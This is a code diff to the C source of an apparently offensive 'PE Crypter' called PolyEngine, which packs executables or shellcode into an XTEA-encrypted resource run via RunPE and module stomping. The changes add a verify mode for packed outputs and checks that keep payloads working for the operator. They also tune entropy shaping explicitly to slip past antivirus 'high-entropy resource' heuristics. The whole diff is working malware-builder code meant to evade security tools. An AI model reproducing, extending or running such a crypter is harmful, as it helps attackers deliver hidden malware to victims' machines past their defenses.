@@ -344,6 +344,10 @@ static void PrintUsage(void) {
     printf("            Auto-detected from MZ header\n");
     printf("  <output>  Output executable\n");
     printf("\n");
+    printf("Verify:\n");
+    printf("  --verify <file>            Check a packed output (PE, payload resource, metadata)\n");
+    printf("                             without running it.  Exit code 0 = OK, 1 = FAIL\n");
+    printf("\n");
     printf("Loader:\n");
     printf("  --stub <path>              Loader stub PE  [default: random ./stub_v0.bin..stub_v3.bin]\n");
     printf("  --preset PRINT|MEDIA|NETWORK|WEB|RANDOM\n");
@@ -465,12 +469,235 @@ static BOOL ResolveStubPath(BUILD_CONFIG* cfg) {
     return TRUE;
 }
 
+/* -------------------------------------------------------------------------
+ *  --verify: structural validation of a packed output
+ *
+ *  Proves a build is structurally sound without executing it.  Everything is
+ *  read-only: the file is mapped as a data image, the metadata block is located
+ *  exactly the way the Stub locates it at runtime (magic == XOR of the four
+ *  key_salt DWORDs) and the sizes recorded there are cross-checked against the
+ *  physical resource length.
+ *
+ *  Returns 0 when every check passes, 1 otherwise — becomes the process exit code.
+ * ------------------------------------------------------------------------- */
+
+typedef struct {
+    int  count;          /* RT_RCDATA entries seen by the enum callback */
+    BOOL isIntId;
+    WORD id;
+    char name[256];      /* only used for string-named entries */
+} RCDATA_ID_CTX;
+
+static BOOL CALLBACK VerifyCollectRcDataId(
+    HMODULE hMod, LPCSTR lpszType, LPSTR lpszName, LONG_PTR lParam)
+{
+    (void)hMod; (void)lpszType;
+    RCDATA_ID_CTX* ctx = (RCDATA_ID_CTX*)lParam;
+    if (ctx->count++ == 0) {
+        ctx->isIntId = IS_INTRESOURCE(lpszName);
+        if (ctx->isIntId) {
+            ctx->id = (WORD)(ULONG_PTR)lpszName;
+        } else {
+            /* String name: copy now — lpszName points to a temporary ANSI buffer. */
+            strncpy_s(ctx->name, sizeof(ctx->name), lpszName, _TRUNCATE);
+        }
+    }
+    return TRUE;
+}
+
+static BOOL CALLBACK VerifyCollectFirstLang(
+    HMODULE hMod, LPCSTR lpszType, LPCSTR lpszName, WORD wLang, LONG_PTR lParam)
+{
+    (void)hMod; (void)lpszType; (void)lpszName;
+    *(LANGID*)lParam = wLang;
+    return FALSE;   /* first language is enough */
+}
+
+static int VerifyPackedFile(const char* path)
+{
+    BYTE*            fileBuf   = NULL;
+    DWORD            fileSize  = 0;
+    HMODULE          hMod      = NULL;
+    HRSRC            hRes      = NULL;
+    DWORD            resSize   = 0;
+    BYTE*            pData     = NULL;
+    BYTE*            pMagic    = NULL;
+    DWORD            metaStart = 0;
+    DWORD            padding   = 0;
+    PAYLOAD_METADATA meta;
+    RCDATA_ID_CTX    idCtx     = {0, FALSE, 0, {0}};
+    LANGID           langId    = MAKELANGID(LANG_NEUTRAL, SUBLANG_NEUTRAL);
+    LPCSTR           resName   = NULL;
+    int              ret       = 1;   /* failure unless every check passes */
+
+    printf("[*] File: %s\n", path);
+
+    /* ---- 1. PE sanity: the loader itself must be a parseable PE32+ ------- */
+    if (!ReadFileToBuffer(path, &fileBuf, &fileSize)) {
+        printf("[!] FAIL: cannot read file (LastError=%lu)\n", GetLastError());
+        goto cleanup;
+    }
+    if (fileSize < sizeof(IMAGE_DOS_HEADER) ||
+        *(WORD*)fileBuf != IMAGE_DOS_SIGNATURE) {
+        printf("[!] FAIL: not a PE (missing MZ header)\n");
+        goto cleanup;
+    }
+    {
+        DWORD              ntOff = (DWORD)((PIMAGE_DOS_HEADER)fileBuf)->e_lfanew;
+        PIMAGE_NT_HEADERS64 pNt;
+
+        if ((DWORD64)ntOff + sizeof(IMAGE_NT_HEADERS64) > fileSize) {
+            printf("[!] FAIL: truncated PE headers (e_lfanew=%lu)\n", ntOff);
+            goto cleanup;
+        }
+        pNt = (PIMAGE_NT_HEADERS64)(fileBuf + ntOff);
+        if (pNt->Signature != IMAGE_NT_SIGNATURE) {
+            printf("[!] FAIL: missing PE signature\n");
+            goto cleanup;
+        }
+        if (pNt->OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC) {
+            printf("[!] FAIL: not PE32+ (optional header magic=0x%04X)\n",
+                   pNt->OptionalHeader.Magic);
+            goto cleanup;
+        }
+    }
+
+    /* ---- 2. Exactly one RT_RCDATA; that is the payload ------------------
+     * LOAD_LIBRARY_AS_DATAFILE only: image-resource mode would activate MUI
+     * redirection and hide the payload behind a .mui lookup. */
+    hMod = LoadLibraryExA(path, NULL, LOAD_LIBRARY_AS_DATAFILE);
+    if (!hMod) {
+        printf("[!] FAIL: cannot map file as data image (LastError=%lu)\n", GetLastError());
+        goto cleanup;
+    }
+
+    EnumResourceNamesA(hMod, (LPCSTR)RT_RCDATA, VerifyCollectRcDataId, (LONG_PTR)&idCtx);
+    if (idCtx.count != 1) {
+        printf("[!] FAIL: expected exactly one RT_RCDATA resource, found %d\n",
+               idCtx.count);
+        goto cleanup;
+    }
+    resName = idCtx.isIntId ? MAKEINTRESOURCEA(idCtx.id) : idCtx.name;
+
+    /* FindResourceA's LANG_NEUTRAL fallback is broken in datafile mode
+     * (ERROR_RESOURCE_NAME_NOT_FOUND even when the entry exists), so resolve
+     * the exact LANGID first and use FindResourceExA. */
+    EnumResourceLanguagesA(hMod, (LPCSTR)RT_RCDATA, resName, VerifyCollectFirstLang, (LONG_PTR)&langId);
+
+    hRes = FindResourceExA(hMod, (LPCSTR)RT_RCDATA, resName, langId);
+    if (!hRes) {
+        printf("[!] FAIL: cannot resolve RT_RCDATA payload (LastError=%lu)\n", GetLastError());
+        goto cleanup;
+    }
+    {
+        HGLOBAL hGlob = LoadResource(hMod, hRes);
+        pData   = hGlob ? (BYTE*)LockResource(hGlob) : NULL;
+        resSize = SizeofResource(hMod, hRes);
+    }
+    if (!pData || resSize == 0) {
+        printf("[!] FAIL: cannot lock RT_RCDATA payload\n");
+        goto cleanup;
+    }
+
+    if (idCtx.isIntId) printf("[+] RT_RCDATA id: %u (0x%04X)\n", (unsigned)idCtx.id, (unsigned)idCtx.id);
+    else               printf("[+] RT_RCDATA name: %s\n", idCtx.name);
+
+    /* ---- 3. Resource must at least hold a block plus one blob byte ------ */
+    if (resSize < sizeof(PAYLOAD_METADATA) + 1) {
+        printf("[!] FAIL: resource too small (%lu bytes, need > %lu)\n",
+               resSize, (DWORD)sizeof(PAYLOAD_METADATA));
+        goto cleanup;
+    }
+
+    /* ---- 4. Locate the metadata block -----------------------------------
+     * UpdateResource may append alignment padding after the data, so probe
+     * magic at every DWORD position in the last 128 bytes — same scan window
+     * as Stub/Payload.c.  A candidate is valid when magic equals the XOR of
+     * the four key_salt words preceding it; there is no fixed constant. */
+    {
+        DWORD searchLimit = (resSize > 128) ? 128 : resSize;
+
+        for (DWORD i = 0; i < searchLimit; i++) {
+            BYTE*             pCand     = pData + resSize - 4 - i;
+            PAYLOAD_METADATA* pMetaCand;
+
+            if ((DWORD)(pCand - pData) < (DWORD)offsetof(PAYLOAD_METADATA, magic)) break;
+
+            pMetaCand = (PAYLOAD_METADATA*)(pCand - offsetof(PAYLOAD_METADATA, magic));
+            if (*(DWORD*)pCand == (pMetaCand->key_salt[0] ^ pMetaCand->key_salt[1] ^
+                                   pMetaCand->key_salt[2] ^ pMetaCand->key_salt[3])) {
+                pMagic = pCand;
+                break;
+            }
+        }
+    }
+    if (!pMagic) {
+        printf("[!] FAIL: no PAYLOAD_METADATA block in the last 128 bytes "
+               "(magic != XOR(key_salt))\n");
+        goto cleanup;
+    }
+
+    metaStart = (DWORD)(pMagic - pData) - (DWORD)offsetof(PAYLOAD_METADATA, magic);
+    memcpy(&meta, pMagic - offsetof(PAYLOAD_METADATA, magic), sizeof(meta));
+
+    /* flags sits in the XTEA-encrypted tail; decrypt a local copy only to
+     * report the payload type — no check below depends on it. */
+    Xtea_CryptMetadata((PBYTE)&meta + METADATA_ENC_OFFSET, METADATA_ENC_LENGTH, meta.key_salt);
+
+    /* ---- 5. Size sanity, mirroring the Stub's own gates ----------------- */
+    if (meta.blobSize == 0) {
+        printf("[!] FAIL: metadata blobSize is 0\n");
+        goto cleanup;
+    }
+    if (meta.stubSize == 0 || meta.stubSize >= meta.blobSize) {
+        printf("[!] FAIL: stubSize %lu not in (0, blobSize %lu)\n",
+                meta.stubSize, meta.blobSize);
+        goto cleanup;
+    }
+
+    /* Layout: [encoded blob = blobSize*2][metadata 280 B][UpdateResource padding].
+     * padding is the slack the scan stepped over (bounded by the 128 B window);
+     * blobSize*2 == metaStart proves the blob accounts for every byte in front
+     * of the block, i.e. resourceSize == blobSize*2 + sizeof(meta) + padding. */
+    padding = resSize - metaStart - (DWORD)sizeof(PAYLOAD_METADATA);
+    if ((DWORD64)meta.blobSize * 2 != (DWORD64)metaStart) {
+        printf("[!] FAIL: blobSize*2 (%llu) != blob offset in resource "
+               "(%lu of %lu, padding %lu)\n",
+               (unsigned long long)meta.blobSize * 2, metaStart, resSize, padding);
+        goto cleanup;
+    }
+
+    printf("[+] Payload type: %s\n",
+           (meta.flags & PAYLOAD_FLAG_IS_SHELLCODE) ? "shellcode (direct exec)" : "PE (RunPE)");
+    printf("[+] origSize: %lu\n", meta.origSize);
+    printf("[+] blobSize: %lu\n", meta.blobSize);
+    printf("[+] stubSize: %lu\n", meta.stubSize);
+    printf("[+] OK\n");
+    ret = 0;
+
+cleanup:
+    if (hMod)    FreeLibrary(hMod);
+    if (fileBuf) HeapFree(GetProcessHeap(), 0, fileBuf);
+    return ret;
+}
+
 int main(int argc, char* argv[]) {
   printf("=============================================\n");
   printf("# PolyEngine - Polymorphic Mutation Engine # \n");
   printf("#                PE Crypter                # \n");
   printf("#                                  By Razz # \n");
   printf("=============================================\n\n");
+
+  /* --verify short-circuits the build path: it takes one path, never a
+   * <input> <output> pair, and never touches BUILD_CONFIG. */
+  if (argc >= 2 && _stricmp(argv[1], "--verify") == 0) {
+      if (argc < 3) {
+          fprintf(stderr, "[!] ERROR: --verify requires a file path\n");
+          PrintUsage();
+          return 1;
+      }
+      return VerifyPackedFile(argv[2]);
+  }
 
   BUILD_CONFIG cfg;
   BuildConfig_Defaults(&cfg);
@@ -561,6 +788,48 @@ int main(int argc, char* argv[]) {
       }
   }
 
+  if (bIsRealPE) {
+      /* Validate what RunPE will require at runtime.  Without this the build
+       * succeeds and the payload dies silently: RunPE rejects PE32 with 106 and
+       * LOADER_EXIT maps every code to 0 in Release, so the operator gets a
+       * well-formed exe that does nothing. */
+      DWORD eLfanew = *(DWORD*)(rawTargetBuffer + 0x3C);
+      if (eLfanew + sizeof(IMAGE_NT_HEADERS) > rawTargetSize) {
+          fprintf(stderr, "[!] ERROR: truncated PE headers (e_lfanew=%lu, file=%lu bytes)\n",
+                  eLfanew, rawTargetSize);
+          SecureZeroMemory(rawTargetBuffer, rawTargetSize);
+          HeapFree(GetProcessHeap(), 0, rawTargetBuffer);
+          return 1;
+      }
+      PIMAGE_NT_HEADERS pNt = (PIMAGE_NT_HEADERS)(rawTargetBuffer + eLfanew);
+
+      if (pNt->FileHeader.Machine != IMAGE_FILE_MACHINE_AMD64) {
+          fprintf(stderr, "[!] ERROR: payload machine 0x%04X is not x64 (0x8664) - RunPE cannot map it\n",
+                  pNt->FileHeader.Machine);
+          SecureZeroMemory(rawTargetBuffer, rawTargetSize);
+          HeapFree(GetProcessHeap(), 0, rawTargetBuffer);
+          return 1;
+      }
+      if (pNt->OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC) {
+          fprintf(stderr, "[!] ERROR: payload is PE32 (Magic 0x%04X), RunPE requires PE32+\n",
+                  pNt->OptionalHeader.Magic);
+          SecureZeroMemory(rawTargetBuffer, rawTargetSize);
+          HeapFree(GetProcessHeap(), 0, rawTargetBuffer);
+          return 1;
+      }
+      if (pNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size == 0) {
+          fprintf(stderr, "[!] ERROR: payload has no base relocations - RunPE maps at an arbitrary\n"
+                          "             address and would crash on the first absolute reference\n");
+          SecureZeroMemory(rawTargetBuffer, rawTargetSize);
+          HeapFree(GetProcessHeap(), 0, rawTargetBuffer);
+          return 1;
+      }
+      if (cfg.exportName[0] != '\0' &&
+          !(pNt->FileHeader.Characteristics & IMAGE_FILE_DLL)) {
+          fprintf(stderr, "[!] WARNING: --export applies to DLL payloads only - ignored for this EXE\n");
+      }
+  }
+
   if (!bIsRealPE) {
       cfg.opsecFlags |= PAYLOAD_FLAG_IS_SHELLCODE;
       if (rawTargetSize >= 2 && rawTargetBuffer[0] == 'M' && rawTargetBuffer[1] == 'Z') {
@@ -568,7 +837,10 @@ int main(int argc, char* argv[]) {
       } else {
           printf("[*] Payload type: raw shellcode (no MZ header) - stub will execute directly\n");
       }
-      /* --export / --arg are meaningless for shellcode; clear silently */
+      if (cfg.exportName[0] != '\0' || cfg.exportArg[0] != '\0') {
+          fprintf(stderr, "[!] WARNING: --export/--arg ignored for shellcode payloads\n");
+      }
+      /* --export / --arg are meaningless for shellcode; clear */
       exportHash       = 0;
       cfg.exportArg[0] = '\0';
   } else {
@@ -657,12 +929,13 @@ int main(int argc, char* argv[]) {
   /* Zero XTEA key from stack — key_salt is still needed for BuildInfectedPE */
   SecureZeroMemory(xteaKey, sizeof(xteaKey));
 
-  /* STEP 8.5: Entropy shaping — map every nibble of the XTEA blob to one
-   * symbol of a per-build 16-letter alphabet (drawn from a-z by
+  /* STEP 8.5: Entropy shaping — map every byte of the XTEA blob to two symbols
+   * of a per-build 24-symbol alphabet (a-z, 0-9, space; drawn by
    * EntropyDeriveAlphabet, seeded with key_salt — no fixed cross-sample
    * charset).  A raw XTEA blob sits at ~8 bits/byte and trips every
    * "high-entropy resource" heuristic; after shaping the .rsrc payload
-   * measures ~4.0 bits/byte over printable text characters.
+   * measures ~4.58 bits/byte over printable text characters, with digits and
+   * spaces mixed in instead of a uniform lowercase-only stream.
    * Cost: 2x resource size.  metadata.blobSize keeps the DECODED size. */
   printf("[*] Phase 8.5: Entropy shaping (nibble-to-text encoding)...\n");
   BYTE entropyAlphabet[16];
@@ -677,11 +950,16 @@ int main(int argc, char* argv[]) {
       return 1;
   }
   EntropyEncode(mutated.pBuffer, decodedBlobSize, encodedBuffer, entropyAlphabet);
-  printf("[+] Entropy shaped: %lu -> %lu bytes (alphabet=%.16s, ~4.0 bits/byte)\n",
+  printf("[+] Entropy shaped: %lu -> %lu bytes (alphabet=%.16s..., ~4.58 bits/byte)\n",
          decodedBlobSize, encodedSize, entropyAlphabet);
 
   /* STEP 9: Verify that at least one preset DLL has an executable section
-   *           large enough to hold the final payload blob.
+   *           large enough to hold the mutated decryptor.
+   *
+   * The stomp only ever needs `mutated.stubSize` bytes (the polymorphic decryptor
+   * plus its landing site inside a RUNTIME_FUNCTION) — the payload blob itself is
+   * never placed in the host's .text.  This check therefore compares against the
+   * decryptor size, not the whole blob.
    *
    * This is a Builder-side sanity check only — Stub handles the failure
    * gracefully (tries the next DLL, returns NULL if all fail).  But the user
@@ -691,7 +969,7 @@ int main(int argc, char* argv[]) {
    *   - Mirror the same 11-DLL pool used by ModuleStomping.c.
    *   - For each of the 3 preset indices: LoadLibraryExA (DONT_RESOLVE_DLL_REFERENCES
    *     so we get a flat mapping with no side effects), walk PE sections, find the
-   *     largest IMAGE_SCN_MEM_EXECUTE section, compare VirtualSize to totalSize.
+   *     largest IMAGE_SCN_MEM_EXECUTE section, compare VirtualSize to stubSize.
    *   - FreeLibrary immediately after inspection.
    *   - If none of the three DLLs is large enough: print a prominent warning and
    *     suggest --preset RANDOM or a different preset. */
@@ -745,23 +1023,23 @@ int main(int argc, char* argv[]) {
 
           FreeLibrary(hMod);
 
-          if (maxExecSize >= (DWORD)mutated.totalSize) {
-              printf("    [+] DLL[%d] %-20s .text=%lu bytes  >= payload %zu bytes  OK\n",
-                     idx, dllName, maxExecSize, mutated.totalSize);
+          if (maxExecSize >= (DWORD)mutated.stubSize) {
+              printf("    [+] DLL[%d] %-20s .text=%lu bytes  >= decryptor %zu bytes  OK\n",
+                     idx, dllName, maxExecSize, mutated.stubSize);
               anyFit = 1;
           } else {
-              printf("    [-] DLL[%d] %-20s .text=%lu bytes  <  payload %zu bytes  TOO SMALL\n",
-                     idx, dllName, maxExecSize, mutated.totalSize);
+              printf("    [-] DLL[%d] %-20s .text=%lu bytes  <  decryptor %zu bytes  TOO SMALL\n",
+                     idx, dllName, maxExecSize, mutated.stubSize);
           }
       }
 
       if (!anyFit) {
           fprintf(stderr,
               "\n[!] WARNING: None of the preset DLLs has an executable section large\n"
-              "             enough for the payload (%zu bytes).\n"
+              "             enough for the decryptor (%zu bytes).\n"
               "             The packed exe will fail at runtime (module-stomp alloc).\n"
-              "             Try a different preset:  --preset WEB (large payloads) / MEDIA / NETWORK / RANDOM\n\n",
-              mutated.totalSize);
+              "             Try a different preset:  --preset RANDOM / MEDIA / NETWORK / WEB\n\n",
+              mutated.stubSize);
 		  /* Warning only — we still proceed with the build, Stub will handle the failure gracefully. */
       }
   }
@@ -916,5 +1194,5 @@ int main(int argc, char* argv[]) {
       HeapFree(GetProcessHeap(), 0, compressedBuffer);
   }
 
-  return 0;
+  return bBuildOk ? 0 : 1;
 }
